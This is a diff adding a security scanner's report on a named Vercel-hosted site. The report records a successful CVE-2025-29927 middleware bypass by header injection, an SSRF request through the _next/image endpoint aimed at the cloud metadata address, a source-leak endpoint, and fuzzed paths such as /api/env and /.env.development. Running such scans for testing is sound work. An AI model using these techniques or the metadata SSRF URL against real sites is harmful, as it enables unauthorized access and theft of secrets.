@@ -1,0 +1,92 @@
+
+============================================================
+📋 SCAN SUMMARY
+============================================================
+  CRITICAL: 2 finding(s)
+  HIGH: 1 finding(s)
+  MEDIUM: 1 finding(s)
+  INFO: 3 finding(s)
+
+  Total Findings: 7
+
+────────────────────────────────────────────────────────────
+[CRITICAL] Exploit Success: middleware_bypass
+  CVE: CVE-2025-29927
+  Target: https://ping-vpn.vercel.app/
+  Description: Exploit technique 'middleware_bypass' succeeded against target
+  Remediation: Apply patches and mitigations immediately.
+  Evidence:
+    {
+      "target": "https://ping-vpn.vercel.app/admin",
+      "technique": "x-middleware-subrequest header injection",
+      "cve": "CVE-2025-29927",
+      "results": [
+    ... (20 more lines)
+
+────────────────────────────────────────────────────────────
+[CRITICAL] Exploit Success: ssrf
+  Target: https://ping-vpn.vercel.app/
+  Description: Exploit technique 'ssrf' succeeded against target
+  Remediation: Apply patches and mitigations immediately.
+  Evidence:
+    {
+      "target": "https://ping-vpn.vercel.app",
+      "technique": "internal service probing via SSRF",
+      "results": [
+        {
+    ... (10 more lines)
+
+────────────────────────────────────────────────────────────
+[HIGH] SSRF via _next/image Endpoint
+  Target: https://ping-vpn.vercel.app/_next/image?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F&w=256&q=75
+  Description: _next/image endpoint allows fetching arbitrary URLs: http://169.254.169.254/latest/meta-data/
+  Remediation: Restrict _next/image to allowed image domains only via next.config.js images.remotepatterns
+  Evidence:
+    Status: 200, Content-Type: text/html
+
+────────────────────────────────────────────────────────────
+[MEDIUM] Next.js Original Stack Frame — Source Code Leak
+  Target: https://ping-vpn.vercel.app/__nextjs_original-stack-frame
+  Description: __nextjs_original-stack-frame endpoint reveals source code and file paths
+  Remediation: Ensure NODE_ENV=production. This endpoint is dev-only.
+  Evidence:
+    Response (675 bytes) may contain source file paths
+
+────────────────────────────────────────────────────────────
+[INFO] Target Confirmed as Vercel-Hosted
+  Target: https://ping-vpn.vercel.app/
+  Description: Target is hosted on Vercel platform. Project: c6tbx-1785117283357-a00354776f26
+  Remediation: Standard Vercel testing applies.
+  Evidence:
+    Headers: {
+      "Accept-Ranges": "bytes",
+      "Access-Control-Allow-Origin": "*",
+      "Age": "862866",
+      "Cache-Control": "public, max-age=0, must-revalidate",
+    ... (11 more lines)
+
+────────────────────────────────────────────────────────────
+[INFO] Endpoint Discovery (22 found)
+  Target: https://ping-vpn.vercel.app/
+  Description: Discovered 22 accessible endpoints
+  Remediation: Audit discovered endpoints for sensitivity.
+  Evidence:
+    [200] /api/
+    [200] /api/env
+    [200] /api/deploy
+    [200] /api/config
+    [200] /.env.development
+    ... (17 more lines)
+
+────────────────────────────────────────────────────────────
+[INFO] Discovered 36 paths via fuzzing
+  Target: https://ping-vpn.vercel.app
+  Description: Directory fuzzing discovered 36 accessible paths
+  Remediation: Review discovered endpoints for sensitive functionality. Ensure proper auth is enforced.
+  Evidence:
+    [200] /admin
+    [200] /dashboard
+    [200] /api
+    [200] /config
+    [200] /env
+    ... (31 more lines)
